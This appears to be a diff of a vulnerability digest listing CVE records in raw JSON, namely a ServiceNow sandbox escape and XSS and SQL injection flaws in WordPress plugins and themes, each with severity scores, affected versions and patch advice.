[ { "lang": "en", "value": "ServiceNow has remediated a sandbox escape security issue that was identified in the ServiceNow AI Platform. This issue could enable an unauthenticated user to bypass script sandbox restrictions and execute arbitrary code on the affected instance.\u00a0\n \nServiceNow deployed an update to hosted instances, and provided the update to our partners and self-hosted customers. ServiceNow detected limited exploitation of this vulnerability prior to remediation, and customers identified as affected were notified directly. We recommend customers promptly apply appropriate updates or upgrade to a patched release if they have not already done so." } ], "id": "CVE-2026-138442", "lastModified": "2026-12-18T19:17:51.840", "metrics": { "cvssMetricV40": [ { "cvssData": { "Automatable": "NOT_DEFINED", "Recovery": "NOT_DEFINED", "Safety": "NOT_DEFINED", "attackComplexity": "LOW", "attackRequirements": "NONE", "attackVector": "NETWORK", "availabilityRequirement": "NOT_DEFINED", "baseScore": 9.3, "baseSeverity": "CRITICAL", "confidentialityRequirement": "NOT_DEFINED", "exploitMaturity": "NOT_DEFINED", "integrityRequirement": "NOT_DEFINED", "modifiedAttackComplexity": "NOT_DEFINED", "modifiedAttackRequirements": "NOT_DEFINED", "modifiedAttackVector": "NOT_DEFINED", "modifiedPrivilegesRequired": "NOT_DEFINED", "modifiedSubAvailabilityImpact": "NOT_DEFINED", "modifiedSubConfidentialityImpact": "NOT_DEFINED", "modifiedSubIntegrityImpact": "NOT_DEFINED", "modifiedUserInteraction": "NOT_DEFINED", "modifiedVulnAvailabilityImpact": "NOT_DEFINED", "modifiedVulnConfidentialityImpact": "NOT_DEFINED", "modifiedVulnIntegrityImpact": "NOT_DEFINED", "privilegesRequired": "NONE", "providerUrgency": "NOT_DEFINED", "subAvailabilityImpact": "NONE", "subConfidentialityImpact": "NONE", "subIntegrityImpact": "NONE", "userInteraction": "NONE", "valueDensity": "NOT_DEFINED", "vectorString": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N/E:X/CR:X/IR:X/AR:X/MAV:X/MAC:X/MAT:X/MPR:X/MUI:X/MVC:X/MVI:X/MVA:X/MSC:X/MSI:X/MSA:X/S:X/AU:X/R:X/V:X/RE:X/U:X", "version": "4.0", "vulnAvailabilityImpact": "HIGH", "vulnConfidentialityImpact": "HIGH", "vulnIntegrityImpact": "HIGH", "vulnerabilityResponseEffort": "NOT_DEFINED" }, "source": "psirt@servicenow.com", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2026-138442", "options": [ { "exploitation": "none" }, { "automatable": "yes" }, { "technicalImpact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-18T18:17:54.210339Z", "version": "2.0.3" } } ] }, "published": "2026-12-17T20:18:10.357", "references": [ { "source": "psirt@servicenow.com", "url": "https://support.servicenow.com/kb?id=kb_article_view\u0026sysparm_article=KB3241765" } ], "sourceIdentifier": "psirt@servicenow.com", "vulnStatus": "Awaiting Analysis", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-470" } ], "source": "psirt@servicenow.com", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-138442", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-18T18:17:54.210339Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-18T18:17:55.261Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "defaultStatus": "unaffected", "product": "ServiceNow AI Platform", "vendor": "ServiceNow", "versions": [ { "lessThan": "Yokohama Patch 13 Hot Fix 5a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 10 Hot Fix 4b", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 12", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 12a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 13", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 5", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 5a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 6", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 7", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 8", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Brazil Patch 1", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Brazil Patch 2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "ServiceNow has remediated a sandbox escape security issue that was identified in the ServiceNow AI Platform. This issue could enable an unauthenticated user to bypass script sandbox restrictions and execute arbitrary code on the affected instance.\u003cspan\u003e\u0026nbsp;\u003c/span\u003e\u003cbr\u003e \u003cbr\u003eServiceNow deployed an update to hosted instances, and provided the update to our partners and self-hosted customers. ServiceNow detected limited exploitation of this vulnerability prior to remediation, and customers identified as affected were notified directly. We recommend customers promptly apply appropriate updates or upgrade to a patched release if they have not already done so.\u0026nbsp;" } ], "value": "ServiceNow has remediated a sandbox escape security issue that was identified in the ServiceNow AI Platform. This issue could enable an unauthenticated user to bypass script sandbox restrictions and execute arbitrary code on the affected instance.\u00a0\n \nServiceNow deployed an update to hosted instances, and provided the update to our partners and self-hosted customers. ServiceNow detected limited exploitation of this vulnerability prior to remediation, and customers identified as affected were notified directly. We recommend customers promptly apply appropriate updates or upgrade to a patched release if they have not already done so." } ], "metrics": [ { "cvssV4_0": { "Automatable": "NOT_DEFINED", "Recovery": "NOT_DEFINED", "Safety": "NOT_DEFINED", "attackComplexity": "LOW", "attackRequirements": "NONE", "attackVector": "NETWORK", "baseScore": 9.3, "baseSeverity": "CRITICAL", "exploitMaturity": "NOT_DEFINED", "privilegesRequired": "NONE", "providerUrgency": "NOT_DEFINED", "subAvailabilityImpact": "NONE", "subConfidentialityImpact": "NONE", "subIntegrityImpact": "NONE", "userInteraction": "NONE", "valueDensity": "NOT_DEFINED", "vectorString": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N", "version": "4.0", "vulnAvailabilityImpact": "HIGH", "vulnConfidentialityImpact": "HIGH", "vulnIntegrityImpact": "HIGH", "vulnerabilityResponseEffort": "NOT_DEFINED" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-470", "description": "CWE-470 Use of Externally-Controlled Input to Select Classes or Code (\u0027Unsafe Reflection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-17T19:46:43.482Z", "orgId": "303448ea-6ef3-4077-ad29-5c9bf253c375", "shortName": "SN" }, "references": [ { "url": "https://support.servicenow.com/kb?id=kb_article_view\u0026sysparm_article=KB3241765" } ], "source": { "discovery": "UNKNOWN" }, "title": "Unauthenticated Sandbox Escape in ServiceNow AI Platform", "x_generator": { "engine": "Vulnogram 1.0.5" } } }, "cveMetadata": { "assignerOrgId": "303448ea-6ef3-4077-ad29-5c9bf253c375", "assignerShortName": "SN", "cveId": "CVE-2026-138442", "datePublished": "2026-12-17T19:46:43.482Z", "dateReserved": "2026-11-29T21:11:06.033Z", "dateUpdated": "2026-12-17T19:46:43.482Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2" } } }
 
 ### [Apache patches max-severity Traffic Server bugs that could expose protected resources](https://securityaffairs.com/206122/security/apache-patches-max-severity-traffic-server-bugs-that-could-expose-protected-resources.html)
 2026-12-21 · Security Affairs
@@ -1375,14 +1637,6 @@ Evidence: first-party · single source · full text
 
 { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-56051", "options": [ { "Exploitation": "none" }, { "Automatable": "no" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-06-29T17:41:59.133514Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-06-29T17:42:11.380Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "tablepress", "product": "TablePress", "vendor": "TablePress", "versions": [ { "changes": [ { "at": "3.3.2", "status": "unaffected" } ], "lessThanOrEqual": "3.3.1", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "Bonds | Patchstack Bug Bounty Program" } ], "datePublic": "2026-06-25T09:48:48.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Input During Web Page Generation (\u0027Cross-site Scripting\u0027) vulnerability in TablePress TablePress tablepress allows Reflected XSS.\u003cp\u003eThis issue affects TablePress: from n/a through 3.3.1.\u003c/p\u003e" } ], "value": "Improper Neutralization of Input During Web Page Generation (\u0027Cross-site Scripting\u0027) vulnerability in TablePress TablePress tablepress allows Reflected XSS.This issue affects TablePress: from n/a through 3.3.1." } ], "impacts": [ { "capecId": "CAPEC-591", "descriptions": [ { "lang": "en", "value": "Reflected XSS" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "LOW", "baseScore": 7.1, "baseSeverity": "HIGH", "confidentialityImpact": "LOW", "integrityImpact": "LOW", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "REQUIRED", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:L", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-79", "description": "Improper Neutralization of Input During Web Page Generation (\u0027Cross-site Scripting\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:05:37.727Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/tablepress/vulnerability/wordpress-tablepress-plugin-3-3-1-reflected-cross-site-scripting-xss-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress TablePress plugin to the latest available version (at least 3.3.2)." } ], "value": "Update the WordPress TablePress plugin to the latest available version (at least 3.3.2)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress TablePress plugin \u003c= 3.3.1 - Reflected Cross Site Scripting (XSS) vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-56051", "datePublished": "2026-06-25T13:12:42.167Z", "dateReserved": "2026-06-18T14:37:51.351Z", "dateUpdated": "2026-12-21T11:05:37.727Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-56051", "date": "2026-12-21", "epss": "0.0023", "percentile": "0.1439" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "tablepress", "product": "TablePress", "vendor": "TablePress", "versions": [ { "changes": [ { "at": "3.3.2", "status": "unaffected" } ], "lessThanOrEqual": "3.3.1", "status": "affected", "version": "n/a", "versionType": "custom" } ] } ], "source": "audit@patchstack.com" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "Unauthenticated Cross Site Scripting (XSS) in TablePress \u003c= 3.3.1 versions." } ], "id": "CVE-2026-56051", "lastModified": "2026-06-29T18:16:38.310", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "LOW", "baseScore": 7.1, "baseSeverity": "HIGH", "confidentialityImpact": "LOW", "integrityImpact": "LOW", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "REQUIRED", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:L", "version": "3.1" }, "exploitabilityScore": 2.8, "impactScore": 3.7, "source": "audit@patchstack.com", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2026-56051", "options": [ { "exploitation": "none" }, { "automatable": "no" }, { "technicalImpact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-06-29T17:41:59.133514Z", "version": "2.0.3" } } ] }, "published": "2026-06-25T14:16:51.030", "references": [ { "source": "audit@patchstack.com", "url": "https://patchstack.com/database/wordpress/plugin/tablepress/vulnerability/wordpress-tablepress-plugin-3-3-1-reflected-cross-site-scripting-xss-vulnerability?_s_id=cve" } ], "sourceIdentifier": "audit@patchstack.com", "vulnStatus": "Deferred", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-79" } ], "source": "audit@patchstack.com", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-56051", "options": [ { "Exploitation": "none" }, { "Automatable": "no" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-06-29T17:41:59.133514Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-06-29T17:42:05.388Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "tablepress", "product": "TablePress", "vendor": "TablePress", "versions": [ { "changes": [ { "at": "3.3.2", "status": "unaffected" } ], "lessThanOrEqual": "3.3.1", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "Bonds | Patchstack Bug Bounty Program" } ], "datePublic": "2026-06-25T09:48:48.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Input During Web Page Generation (\u0027Cross-site Scripting\u0027) vulnerability in TablePress TablePress tablepress allows Reflected XSS.\u003cp\u003eThis issue affects TablePress: from n/a through 3.3.1.\u003c/p\u003e" } ], "value": "Improper Neutralization of Input During Web Page Generation (\u0027Cross-site Scripting\u0027) vulnerability in TablePress TablePress tablepress allows Reflected XSS.This issue affects TablePress: from n/a through 3.3.1." } ], "impacts": [ { "capecId": "CAPEC-591", "descriptions": [ { "lang": "en", "value": "Reflected XSS" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "LOW", "baseScore": 7.1, "baseSeverity": "HIGH", "confidentialityImpact": "LOW", "integrityImpact": "LOW", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "REQUIRED", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:L", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-79", "description": "Improper Neutralization of Input During Web Page Generation (\u0027Cross-site Scripting\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:05:37.727Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/tablepress/vulnerability/wordpress-tablepress-plugin-3-3-1-reflected-cross-site-scripting-xss-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress TablePress plugin to the latest available version (at least 3.3.2)." } ], "value": "Update the WordPress TablePress plugin to the latest available version (at least 3.3.2)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress TablePress plugin \u003c= 3.3.1 - Reflected Cross Site Scripting (XSS) vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-56051", "datePublished": "2026-06-25T13:12:42.167Z", "dateReserved": "2026-06-18T14:37:51.351Z", "dateUpdated": "2026-12-21T11:05:37.727Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2" } } }
 
-### [(Previdian) CVE-2026-141032 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2026-141032)
-2026-12-21 · CIRCL KEV (exploited CVEs)
-Evidence: first-party · single source · full text
-
-> " } ), "tags": ( "x_known-exploited-vulnerability", "x_open-source" ), "title": "WordPress Product Filter by WBW plugin \u003c 4
-
-{ "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-141032", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T14:06:04.474594Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-05T15:16:40.391Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "woo-product-filter", "product": "Product Filter by WBW", "vendor": "WPFactory", "versions": [ { "changes": [ { "at": "4.0.2", "status": "unaffected" } ], "lessThan": "4.0.2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "nh4tvd | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-03T11:56:01.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.\u003cp\u003eThis issue affects Product Filter by WBW: from n/a before 4.0.2.\u003c/p\u003e" } ], "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.This issue affects Product Filter by WBW: from n/a before 4.0.2." } ], "impacts": [ { "capecId": "CAPEC-7", "descriptions": [ { "lang": "en", "value": "Blind SQL Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "NONE", "baseScore": 5.8, "baseSeverity": "MEDIUM", "confidentialityImpact": "LOW", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:06:46.631Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/woo-product-filter/vulnerability/wordpress-product-filter-by-wbw-plugin-4-0-2-sql-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress Product Filter by WBW plugin \u003c 4.0.2 - SQL Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-141032", "datePublished": "2026-12-05T12:09:27.627Z", "dateReserved": "2026-12-01T09:17:16.688Z", "dateUpdated": "2026-12-21T11:06:46.631Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-141032", "date": "2026-12-21", "epss": "0.00467", "percentile": "0.42011" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "woo-product-filter", "product": "Product Filter by WBW", "vendor": "WPFactory", "versions": [ { "changes": [ { "at": "4.0.2", "status": "unaffected" } ], "lessThan": "4.0.2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "source": "audit@patchstack.com" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.This issue affects Product Filter by WBW: from n/a before 4.0.2." } ], "id": "CVE-2026-141032", "lastModified": "2026-12-05T16:18:23.080", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "NONE", "baseScore": 5.8, "baseSeverity": "MEDIUM", "confidentialityImpact": "LOW", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 1.4, "source": "audit@patchstack.com", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2026-141032", "options": [ { "exploitation": "none" }, { "automatable": "yes" }, { "technicalImpact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T14:06:04.474594Z", "version": "2.0.3" } } ] }, "published": "2026-12-05T13:18:19.947", "references": [ { "source": "audit@patchstack.com", "url": "https://patchstack.com/database/wordpress/plugin/woo-product-filter/vulnerability/wordpress-product-filter-by-wbw-plugin-4-0-2-sql-injection-vulnerability?_s_id=cve" } ], "sourceIdentifier": "audit@patchstack.com", "vulnStatus": "Deferred", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-89" } ], "source": "audit@patchstack.com", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-141032", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T14:06:04.474594Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-05T15:12:05.852Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "woo-product-filter", "product": "Product Filter by WBW", "vendor": "WPFactory", "versions": [ { "changes": [ { "at": "4.0.2", "status": "unaffected" } ], "lessThan": "4.0.2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "nh4tvd | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-03T11:56:01.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.\u003cp\u003eThis issue affects Product Filter by WBW: from n/a before 4.0.2.\u003c/p\u003e" } ], "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.This issue affects Product Filter by WBW: from n/a before 4.0.2." } ], "impacts": [ { "capecId": "CAPEC-7", "descriptions": [ { "lang": "en", "value": "Blind SQL Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "NONE", "baseScore": 5.8, "baseSeverity": "MEDIUM", "confidentialityImpact": "LOW", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:06:46.631Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/woo-product-filter/vulnerability/wordpress-product-filter-by-wbw-plugin-4-0-2-sql-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress Product Filter by WBW plugin \u003c 4.0.2 - SQL Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-141032", "datePublished": "2026-12-05T12:09:27.627Z", "dateReserved": "2026-12-01T09:17:16.688Z", "dateUpdated": "2026-12-21T11:06:46.631Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2" } } }
-
 ### [(Previdian) CVE-2026-152407 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2026-152407)
 2026-12-21 · CIRCL KEV (exploited CVEs)
 Evidence: first-party · single source · full text
@@ -1391,13 +1645,13 @@ Evidence: first-party · single source · full text
 
 { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-152407", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-20T16:21:02.947316Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-20T16:35:12.594Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://themeforest.net", "defaultStatus": "unaffected", "packageName": "xstore", "product": "XStore", "vendor": "8theme.com", "versions": [ { "changes": [ { "at": "9.7.12", "status": "unaffected" } ], "lessThan": "9.7.12", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "daroo | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-17T17:36:58.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in 8theme.com XStore xstore allows Blind SQL Injection.\u003cp\u003eThis issue affects XStore: from n/a before 9.7.12.\u003c/p\u003e" } ], "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in 8theme.com XStore xstore allows Blind SQL Injection.This issue affects XStore: from n/a before 9.7.12." } ], "impacts": [ { "capecId": "CAPEC-7", "descriptions": [ { "lang": "en", "value": "Blind SQL Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "LOW", "baseScore": 9.3, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:L", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:11:54.042Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/theme/xstore/vulnerability/wordpress-xstore-theme-9-7-12-sql-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress XStore theme to the latest available version (at least 9.7.12)." } ], "value": "Update the WordPress XStore theme to the latest available version (at least 9.7.12)." } ], "tags": [ "x_known-exploited-vulnerability" ], "title": "WordPress XStore theme \u003c 9.7.12 - SQL Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": 